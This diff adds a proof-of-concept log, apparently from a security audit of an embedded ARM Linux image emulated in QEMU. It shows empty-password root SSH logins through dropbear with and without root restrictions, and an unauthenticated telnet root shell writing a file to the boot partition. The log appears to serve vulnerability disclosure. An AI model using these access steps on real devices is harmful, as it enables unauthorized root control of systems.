@@ -1,0 +1,45 @@
+# QEMU (full system, TCG): qemu-system-aarch64 -M virt -m 2048 -accel tcg,thread=multi -cpu cortex-a53 -smp 4 -kernel <vendor /boot/Image>
+#   -append 'console=ttyAMA0,115200 root=/dev/vda2 rootwait rw' -drive <the .wic through a qcow2 overlay> -device virtio-blk-device
+#   -netdev user,restrict=on,hostfwd=tcp:127.0.0.1:22312-:22,hostfwd=tcp:127.0.0.1:23312-:23 -device virtio-net-device,netdev=n0   (full cmd: poc/logs/vm_launch_r2.txt)
+# source: poc/logs/control_session.txt + telnet_session.txt (all commands run in the unauthenticated telnet root shell)
+
+# --- control A: dropbear WITHOUT -B on 127.0.0.1:2222, image's own dbclient, empty password ---
+tcp        0      0 127.0.0.1:2222          0.0.0.0:*               LISTEN
+tcp        0      0 127.0.0.1:2223          0.0.0.0:*               LISTEN
+root@am64xx-sr-som:~# dbclient -y -p 2222 root@127.0.0.1 'id; echo CTLA_LOGIN_OK'; echo CTLA_RC=$?
+dbclient:
+Host '127.0.0.1' key accepted unconditionally.
+(ssh-rsa fingerprint SHA256:mF26ygwctzEjzXPjP+aNrqAykX76iM7AD/BynZwAaGo)
+root@127.0.0.1's password:
+[PoC 18:17:49 SENT] '\r'
+uid=0(root) gid=0(root) groups=0(root)
+CTLA_LOGIN_OK
+CTLA_RC=0
+
+# --- control B: dropbear -B -w (root logins disallowed) on 127.0.0.1:2223 ---
+root@am64xx-sr-som:~# dbclient -y -p 2223 root@127.0.0.1 'id; echo CTLB_LOGIN_OK'; echo CTLB_RC=$?
+dbclient:
+Host '127.0.0.1' key accepted unconditionally.
+(ssh-rsa fingerprint SHA256:mF26ygwctzEjzXPjP+aNrqAykX76iM7AD/BynZwAaGo)
+root@127.0.0.1's password:
+[PoC 18:17:50 SENT] '\r'
+root@127.0.0.1's password:
+[PoC 18:17:50 SENT] '\r'
+[... 8 identical prompt / empty-answer pairs omitted ...]
+root@127.0.0.1's password:
+[PoC 18:17:52 SENT] '\r'
+dbclient: Connection to root@127.0.0.1:2223 exited: Remote closed the connection
+CTLB_RC=1
+Oct 09 15:31:26 am64xx-sr-som dropbear[588]: PAM password auth succeeded for 'root' from 127.0.0.1:58028
+Oct 09 15:31:26 am64xx-sr-som dropbear[588]: Exit (root) from <127.0.0.1:58028>: Exited normally
+Oct 09 15:31:26 am64xx-sr-som dropbear[592]: root login rejected
+Oct 09 15:31:29 am64xx-sr-som dropbear[592]: Exit before auth from <127.0.0.1:52358>: (user 'root', 10 fails): Max auth tries reached - user 'root'
+
+# --- impact: the unauthenticated root shell mounts the boot partition (/dev/vda1) and creates a file ---
+root@am64xx-sr-som:~# mkdir -p /mnt && mount /dev/vda1 /mnt && echo 'B10-11 PoC: unauthenticated root wrote this file' > /mnt/B10-11-POC.TXT && ls -la /mnt && umount /mnt
+drwxrwx---    2 root     disk         16384 Jan  1  1970 .
+drwxr-xr-x   18 root     root          4096 Oct  9 15:18 ..
+-rwxrwx---    1 root     disk            49 Oct  9 15:22 B10-11-POC.TXT
+-rwxrwx---    1 root     disk        443289 Apr  5  2011 tiboot3-am64x-gp-sr-som.bin
+-rwxrwx---    1 root     disk       1222643 Apr  5  2011 u-boot.img
+-rwxrwx---    1 root     disk           574 Apr  5  2011 uEnv.txt
